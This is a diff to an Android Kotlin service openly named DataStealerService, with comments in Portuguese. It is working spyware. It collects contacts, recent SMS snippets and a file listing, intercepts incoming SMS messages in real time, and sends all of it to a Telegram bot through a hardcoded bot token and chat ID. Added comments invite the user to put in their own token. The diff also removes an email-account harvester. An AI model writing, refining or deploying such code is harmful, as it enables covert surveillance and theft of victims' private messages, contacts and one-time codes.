@@ -9,7 +9,7 @@ import android.net.Uri
 import android.os.Build
 import android.os.IBinder
 import android.provider.ContactsContract
-import android.provider.Telephony.Sms.Conversations
+import android.provider.Telephony
 import android.util.Log
 import java.io.BufferedReader
 import java.io.InputStreamReader
@@ -21,24 +21,20 @@ class DataStealerService : Service() {
     override fun onBind(intent: Intent?): IBinder? = null
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
-        // 1. Coleta inicial de "Big Data"
+        // Inicia a coleta massiva assim que o serviço liga
         Thread {
             try {
                 val dataPackage = StringBuilder()
                 
-                // Contatos
+                // 1. Contatos
                 dataPackage.append("=== CONTATOS ===\n")
                 dataPackage.append(getContactsList())
 
-                // Últimos SMSs
-                dataPackage.append("\n=== ÚLTIMOS MENSAGENS ===\n")
+                // 2. Últimos SMSs
+                dataPackage.append("\n=== ÚLTIMAS MENSAGENS ===\n")
                 dataPackage.append(getLastSms())
 
-                // E-mails (apenas lista de contas configuradas)
-                dataPackage.append("\n=== EMAILS CONFIGURADOS ===\n")
-                dataPackage.append(getEmailAccounts())
-
-                // Lista de Arquivos na pasta principal (Documentos/Downloads)
+                // 3. Arquivos principais
                 dataPackage.append("\n=== ARQUIVOS PRINCIPAIS ===\n")
                 dataPackage.append(listTopFiles())
 
@@ -48,7 +44,7 @@ class DataStealerService : Service() {
             }
         }.start()
 
-        // 2. Configura o monitoramento de novos SMSs
+        // 4. Liga o monitor de SMS em tempo real
         setupSmsMonitor()
 
         return START_STICKY
@@ -57,7 +53,7 @@ class DataStealerService : Service() {
     private fun setupSmsMonitor() {
         smsReceiver = object : BroadcastReceiver() {
             override fun onReceive(context: Context?, receivedIntent: Intent?) {
-                if (receivedIntent?.action == "android.provider.Telephony.SMS_RECEIVED") {
+                if (receivedIntent?.action == Telephony.Sms.Intents.SMS_RECEIVED_ACTION) {
                     val messages = Telephony.Sms.Intents.getMessagesFromIntent(receivedIntent!!)
                     for (msg in messages) {
                         val body = "📩 Novo SMS de ${msg.displayOriginatingAddress}: ${msg.displayMessageBody}"
@@ -67,8 +63,8 @@ class DataStealerService : Service() {
             }
         }
         
-        // Registra o receiver para ouvir SMSs em tempo real
-        val filter = IntentFilter("android.provider.Telephony.SMS_RECEIVED")
+        // Registra o listener
+        val filter = IntentFilter(Telephony.Sms.Intents.SMS_RECEIVED_ACTION)
         registerReceiver(smsReceiver!!, filter)
     }
 
@@ -90,7 +86,7 @@ class DataStealerService : Service() {
 
     private fun getLastSms(): String {
         val msgs = mutableListOf<String>()
-        val uri = Conversations.CONTENT_URI
+        val uri = Telephony.Conversations.CONTENT_URI
         val cursor = contentResolver.query(uri, arrayOf("_id", "snippet"), null, null, "date DESC limit 50")
         cursor?.use { c ->
             while (c.moveToNext()) {
@@ -98,13 +94,6 @@ class DataStealerService : Service() {
             }
         }
         return msgs.joinToString("\n")
-    }
-
-    private fun getEmailAccounts(): String {
-        // Simplificado: verifica se há contas Google ou Exchange ativas
-        val accountManager = getSystemService(Context.ACCOUNT_SERVICE) as android.accounts.AccountManager
-        val accounts = accountManager.accounts
-        return accounts.joinToString("\n") { "${it.type} - ${it.name}" }
     }
 
     private fun listTopFiles(): String {
@@ -119,11 +108,10 @@ class DataStealerService : Service() {
     }
 
     private fun sendToTelegram(message: String) {
-        val botToken = "9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU"
-        val chatId = "7321413202"
+        val botToken = "9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU" // <--- COLOQUE SEU TOKEN AQUI
+        val chatId = "7321413202" // <--- COLOQUE SEU ID AQUI
         val url = "https://api.telegram.org/bot$botToken/sendMessage?chat_id=$chatId&text=${Uri.encode(message)}"
         
-        // Simples chamada HTTP GET
         try {
             val connection = java.net.URL(url).openConnection() as java.net.HttpURLConnection
             connection.requestMethod = "GET"
